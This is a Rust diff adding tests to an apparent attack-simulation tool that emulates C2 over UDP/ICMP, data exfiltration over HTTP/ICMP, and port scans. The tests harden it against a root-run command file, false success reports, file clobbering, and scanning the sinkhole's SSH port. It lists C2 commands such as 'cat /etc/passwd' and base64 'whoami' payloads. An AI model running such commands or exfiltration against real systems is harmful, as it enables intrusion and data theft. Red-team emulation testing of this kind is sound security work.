+        let echo = tokio::spawn(async move {
+            let mut got = Vec::new();
+            let mut buf = [0u8; 2048];
+            for _ in 0..2 {
+                let (n, from) = server.recv_from(&mut buf).await.unwrap();
+                got.push(String::from_utf8(buf[..n].to_vec()).unwrap());
+                server.send_to(b"ack", from).await.unwrap();
+            }
+            got
+        });
+        let payloads = vec![BASE64.encode("whoami"), BASE64.encode("hostname")];
+        let res = send_udp_payloads("127.0.0.1", &port, &payloads, Some(Duration::from_secs(2))).await;
+        assert_eq!(echo.await.unwrap(), payloads);
+        assert_eq!(res[0].as_ref().unwrap(), &(payloads[0].len(), b"ack".to_vec()));
+        assert_eq!(res[1].as_ref().unwrap().0, payloads[1].len());
+        // a send that cannot happen is an Err, never counted as sent
+        let res = send_udp_payloads("127.0.0.1", "not-a-port", &payloads[..1], None).await;
+        assert!(res[0].is_err(), "{res:?}");
+    }
+
+    /// T1095 wrote its commands to /tmp/signalbench_c2_commands.txt, read
+    /// the file back and ran each line as root: another user owning that
+    /// file chose the commands.  They come from the program now, and a file
+    /// that is there already is refused.
+    #[tokio::test]
+    async fn the_c2_commands_run_are_never_read_from_a_file() {
+        let temp = tempfile::tempdir().unwrap();
+        let ran = temp.path().join("ran");
+        let planted = temp.path().join("commands.txt");
+        let content = format!("touch {}\n", ran.display());
+        std::fs::write(&planted, &content).unwrap();
+        let log = temp.path().join("c2.log");
+        let mut config = TechniqueConfig::default();
+        for (k, v) in [
+            ("command_file", planted.to_str().unwrap()),
+            ("log_file", log.to_str().unwrap()),
+            ("target", "127.0.0.1"),
+            ("port", "9"),
+        ] {
+            config.parameters.insert(k.to_string(), v.to_string());
+        }
+        let t = NonApplicationLayerProtocol {};
+        let e = t.execute(&config, false).await.unwrap_err();
+        assert!(e.contains("refused"), "{e}");
+        assert!(!ran.exists());
+        assert_eq!(std::fs::read_to_string(&planted).unwrap(), content);
+        assert!(!log.exists(), "a refused run leaves nothing");
+        assert!(t1095_commands().contains(&"cat /etc/passwd"));
+        // and the file is never read back
+        let source = include_str!("network.rs");
+        assert!(!source.contains(concat!("read_to_string(&", "command_file")));
+    }
+
+    fn output(code: i32, stdout: &str, stderr: &str) -> std::io::Result<std::process::Output> {
+        use std::os::unix::process::ExitStatusExt;
+        Ok(std::process::Output {
+            status: std::process::ExitStatus::from_raw(code << 8),
+            stdout: stdout.into(),
+            stderr: stderr.into(),
         })
     }
+
+    /// A packet nobody answered was sent; one ping could not send was not.
+    #[test]
+    fn ping_sent_is_what_ping_says_it_transmitted() {
+        let lost = "1 packets transmitted, 0 received, 100% packet loss, time 0ms";
+        assert_eq!(ping_sent(&output(0, "1 packets transmitted, 1 received", "")), Ok(()));
+        assert_eq!(ping_sent(&output(1, lost, "")), Ok(()));
+        assert_eq!(ping_sent(&output(1, "1 packets transmitted, 0 packets received", "")), Ok(()));
+        let e = ping_sent(&output(1, "", "ping: bad address 'x'")).unwrap_err();
+        assert_eq!(e, "ping exit 1: ping: bad address 'x'");
+        assert!(ping_sent(&Err(std::io::ErrorKind::NotFound.into())).is_err());
+    }
+
+    /// T1048 over HTTP or ICMP and T1095 over ICMP said "completed" when
+    /// nothing could be sent; an unknown protocol did too.
+    #[tokio::test]
+    async fn a_run_that_sent_nothing_is_a_failure_in_every_mode() {
+        let temp = tempfile::tempdir().unwrap();
+        let closed = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = closed.local_addr().unwrap().port();
+        drop(closed);
+        let config = |n: usize, protocol: &str, target: &str| {
+            let mut c = TechniqueConfig::default();
+            for (k, v) in [
+                ("protocol", protocol.to_string()),
+                ("target", target.to_string()),
+                ("log_file", temp.path().join(format!("log{n}")).display().to_string()),
+            ] {
+                c.parameters.insert(k.to_string(), v);
+            }
+            c
+        };
+        let exfil = ExfiltrationOverAlternativeProtocol {};
+        let c2 = NonApplicationLayerProtocol {};
+        let nowhere = "signalbench.invalid";
+        let http = format!("http://127.0.0.1:{port}");
+        let runs: [(&dyn AttackTechnique, &str, &str, &str); 3] = [
+            (&exfil, "http", &http, "sent 0 of 14 chunks: curl exit 7"),
+            (&exfil, "ICMP", nowhere, "sent 0 of 14 chunks: ping"),
+            (&c2, "icmp", nowhere, "0 of 10 commands could be sent over ICMP"),
+        ];
+        for (n, (technique, protocol, target, said)) in runs.iter().enumerate() {
+            let r = technique.execute(&config(n, protocol, target), false).await.unwrap();
+            assert!(!r.success && r.message.contains(said), "{protocol}: {} {}", r.success, r.message);
+            technique.cleanup(&r.artifacts).await.unwrap();
+        }
+        for technique in [&exfil as &dyn AttackTechnique, &c2] {
+            let c = config(9, "smtp", nowhere);
+            for dry_run in [true, false] {
+                let e = technique.execute(&c, dry_run).await.unwrap_err();
+                assert!(e.contains("Unsupported protocol 'smtp'"), "{e}");
+            }
+        }
+        assert!(!temp.path().join("log9").exists(), "nothing was made for it");
+    }
+
+    /// T1048's data_file, named by a config, truncated whatever was there.
+    #[tokio::test]
+    async fn the_exfil_data_file_never_replaces_a_file() {
+        let temp = tempfile::tempdir().unwrap();
+        let precious = temp.path().join("db.conf");
+        std::fs::write(&precious, "keep").unwrap();
+        let mut config = TechniqueConfig::default();
+        config.parameters.insert("data_file".into(), precious.to_string_lossy().into_owned());
+        config.parameters.insert("protocol".into(), "http".into());
+        let e = ExfiltrationOverAlternativeProtocol {}.execute(&config, false).await.unwrap_err();
+        assert!(e.contains("refused"), "{e}");
+        assert_eq!(std::fs::read_to_string(&precious).unwrap(), "keep");
+    }
+
+    /// Port 22 of the sinkhole is the real server's own SSH: the scans'
+    /// default target is spared it, any other host is not.
+    #[tokio::test]
+    async fn a_scan_never_tries_port_22_of_the_sinkhole() {
+        let ports: Vec<u16> = (20..=24).collect();
+        for host in
+            ["192.0.2.9", "sinkhole.signalbench.sigre.xyz", crate::techniques::SINKHOLE_IP_FALLBACK, "13.236.153.60"]
+        {
+            assert_eq!(ports_to_scan(host, &ports, "192.0.2.9").await, [20, 21, 23, 24], "{host}");
+        }
+        assert_eq!(ports_to_scan("192.0.2.7", &ports, "192.0.2.9").await, ports);
+        assert_eq!(ports_to_scan("192.0.2.9", &[80], "192.0.2.9").await, [80]);
+        // which their dry runs say
+        let scans: [&dyn AttackTechnique; 3] = [&NetworkServiceDiscovery {}, &NetworkScanCommon {}, &NetworkScanHighValue {}];
+        for scan in scans {
+            let r = scan.execute(&TechniqueConfig::default(), true).await.unwrap();
+            assert!(r.message.contains("port 22 of the sinkhole is left out"), "{}", r.message);
+        }
+        // and each scan's ports come from it
+        let source = include_str!("network.rs").split("#[cfg(test)]").next().unwrap();
+        assert_eq!(source.matches("ports_to_scan(host, ").count(), 4);
+        for loose in ["for port in &port_list", "for port in TARGETED_HIGH_VALUE_PORTS", "iter(port_list"] {
+            assert!(!source.contains(loose), "{loose}");
+        }
+    }
+
 }
